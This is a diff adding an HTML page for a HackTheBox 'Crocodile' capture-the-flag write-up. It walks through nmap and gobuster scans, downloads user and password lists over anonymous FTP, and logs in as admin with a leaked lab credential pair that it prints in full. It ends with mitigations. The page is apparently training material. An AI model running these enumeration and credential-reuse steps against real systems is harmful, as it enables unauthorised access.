@@ -1,0 +1,249 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Crocodile">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Very Easy">
+    <meta name="machine-date" content="2025-07-27">
+    <meta name="machine-tags" content="nmap, ftp, gobuster, cleartext-credentials, web">
+    <meta name="machine-description" content="Starting Point Tier 1. Anonymous FTP leaks a user and password list that opens a hidden login.php.">
+    <title>exo-exe // Crocodile</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Crocodile</h1>
+                    <p class="post-subtitle">Credentials from anonymous FTP reused on a hidden login page</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 27th July 2025</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-veryeasy">Very Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, ftp, gobuster, cleartext-credentials, web</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>Anonymous FTP held two files listing usernames and passwords. A second Gobuster scan with <code>-x php,html</code> found <code>login.php</code>, and one of the leaked credential pairs logged in as admin.</p>
+                    <h2>Enumeration</h2>
+                    <p>We can use NMAP to scan the network:</p>
+                    <pre><code>nmap -sC -sV 10.129.129.160
+</code></pre>
+                    <p>Network Scan Results:</p>
+                    <pre><code>Starting Nmap 7.95 ( https://nmap.org ) at 2025-07-27 19:54 BST
+Nmap scan report for 10.129.129.160
+Host is up (0.087s latency).
+Not shown: 998 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+21/tcp open  ftp     vsftpd 3.0.3
+| ftp-anon: Anonymous FTP login allowed (FTP code 230)
+| -rw-r--r--    1 ftp      ftp            33 Jun 08  2021 allowed.userlist
+|_-rw-r--r--    1 ftp      ftp            62 Apr 20  2021 allowed.userlist.passwd
+| ftp-syst:
+|   STAT:
+| FTP server status:
+|      Connected to ::ffff:10.10.14.50
+|      Logged in as ftp
+|      TYPE: ASCII
+|      No session bandwidth limit
+|      Session timeout in seconds is 300
+|      Control connection is plain text
+|      Data connections will be plain text
+|      At session startup, client count was 1
+|      vsFTPd 3.0.3 - secure, fast, stable
+|_End of status
+80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+|_http-title: Smash - Bootstrap Business Template
+|_http-server-header: Apache/2.4.41 (Ubuntu)
+Service Info: OS: Unix
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 10.75 seconds
+</code></pre>
+                    <h2>Foothold</h2>
+                    <p>From the results theres a couple of interesting things. We can see a FTP server that allows us to login anonymously along with a webserver. Firstly lets login to the server and collect any useful files:</p>
+                    <pre><code>Connected to 10.129.129.160.
+220 (vsFTPd 3.0.3)
+Name (10.129.129.160:exo): anonymous
+230 Login successful.
+Remote system type is UNIX.
+Using binary mode to transfer files.
+ftp&gt; ls
+229 Entering Extended Passive Mode (|||40695|)
+150 Here comes the directory listing.
+-rw-r--r--    1 ftp      ftp            33 Jun 08  2021 allowed.userlist
+-rw-r--r--    1 ftp      ftp            62 Apr 20  2021 allowed.userlist.passwd
+226 Directory send OK.
+ftp&gt; get allowed.userlist
+local: allowed.userlist remote: allowed.userlist
+229 Entering Extended Passive Mode (|||44963|)
+150 Opening BINARY mode data connection for allowed.userlist (33 bytes).
+100% |***********************************************************************|    33       19.80 KiB/s    00:00 ETA
+226 Transfer complete.
+33 bytes received in 00:00 (0.36 KiB/s)
+ftp&gt; get allowed.userlist.passwd
+local: allowed.userlist.passwd remote: allowed.userlist.passwd
+229 Entering Extended Passive Mode (|||41754|)
+150 Opening BINARY mode data connection for allowed.userlist.passwd (62 bytes).
+100% |***********************************************************************|    62      513.10 KiB/s    00:00 ETA
+226 Transfer complete.
+62 bytes received in 00:00 (0.70 KiB/s)
+</code></pre>
+                    <p>Next we need to read the contents of the files in our terminal using cat:</p>
+                    <pre><code>cat allowed.userlist
+aron
+pwnmeow
+egotisticalsw
+admin
+
+cat allowed.userlist.passwd
+root
+Supersecretpassword1
+@BaASD&amp;9032123sADS
+rKXM59ESxesUFHAd
+</code></pre>
+                    <p>We can try these credentials on the FTP server but it wont work as you're only meant to login anonymously and there's no login portal on the website using the previous GoBuster command:</p>
+                    <pre><code>gobuster dir -w /usr/share/wordlists/dirb/common.txt -u 10.129.129.160
+===============================================================
+Gobuster v3.6
+by OJ Reeves (@TheColonial) &amp; Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://10.129.129.160
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                /usr/share/wordlists/dirb/common.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.6
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+/.hta                 (Status: 403) [Size: 279]
+/.htaccess            (Status: 403) [Size: 279]
+/.htpasswd            (Status: 403) [Size: 279]
+/assets               (Status: 301) [Size: 317] [--&gt; http://10.129.129.160/assets/]
+/css                  (Status: 301) [Size: 314] [--&gt; http://10.129.129.160/css/]
+/dashboard            (Status: 301) [Size: 320] [--&gt; http://10.129.129.160/dashboard/]
+/fonts                (Status: 301) [Size: 316] [--&gt; http://10.129.129.160/fonts/]
+/index.html           (Status: 200) [Size: 58565]
+/js                   (Status: 301) [Size: 313] [--&gt; http://10.129.129.160/js/]
+/server-status        (Status: 403) [Size: 279]
+Progress: 4614 / 4615 (99.98%)
+===============================================================
+Finished
+===============================================================
+</code></pre>
+                    <p>Fortunately we are provided a new GoBuster command to probe more on the website looking for specific file types:</p>
+                    <pre><code>gobuster dir --url http://10.129.129.160/ --wordlist /usr/share/wordlists/dirbuster/directory-list-2.3-small.txt -x php,html
+</code></pre>
+                    <p>This returns much better results fortunately:</p>
+                    <pre><code>===============================================================
+Gobuster v3.6
+by OJ Reeves (@TheColonial) &amp; Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://10.129.129.160/
+[+] Method:                  GET
+[+] Threads:                 10
+[+] Wordlist:                /usr/share/wordlists/dirbuster/directory-list-2.3-small.txt
+[+] Negative Status codes:   404
+[+] User Agent:              gobuster/3.6
+[+] Extensions:              php,html
+[+] Timeout:                 10s
+===============================================================
+Starting gobuster in directory enumeration mode
+===============================================================
+/.html                (Status: 403) [Size: 279]
+/index.html           (Status: 200) [Size: 58565]
+/.php                 (Status: 403) [Size: 279]
+/login.php            (Status: 200) [Size: 1577]
+/assets               (Status: 301) [Size: 317] [--&gt; http://10.129.129.160/assets/]
+/css                  (Status: 301) [Size: 314] [--&gt; http://10.129.129.160/css/]
+/js                   (Status: 301) [Size: 313] [--&gt; http://10.129.129.160/js/]
+/logout.php           (Status: 302) [Size: 0] [--&gt; login.php]
+/config.php           (Status: 200) [Size: 0]
+/fonts                (Status: 301) [Size: 316] [--&gt; http://10.129.129.160/fonts/]
+/dashboard            (Status: 301) [Size: 320] [--&gt; http://10.129.129.160/dashboard/]
+</code></pre>
+                    <p>The login.php option is quite interesting and might be where we need to enter the credentials we found earlier. Since the lists are small enough we can try by hand but if the lists were large enough you may be able to find a Metasploit module to brute force it. Using the below credentials we are logged in:</p>
+                    <pre><code>admin:rKXM59ESxesUFHAd
+</code></pre>
+                    <p>We also see the flag on the homepage of the server manager:</p>
+                    <pre><code># Here is your flag: [flag redacted]
+</code></pre>
+                    <h2>Flags</h2>
+                    <p>Flag captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>I like this machine. They are beginning to make you use multiple tools and link them together to get in the mindset. It covers FTP and directory enumeration which is fun and something that I'm use to.</p>
+                    <ul>
+                        <li>Never store credentials in clear text, least of all on an anonymous FTP share.</li>
+                        <li>Disable anonymous FTP and add rate limiting / lockout to web logins.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
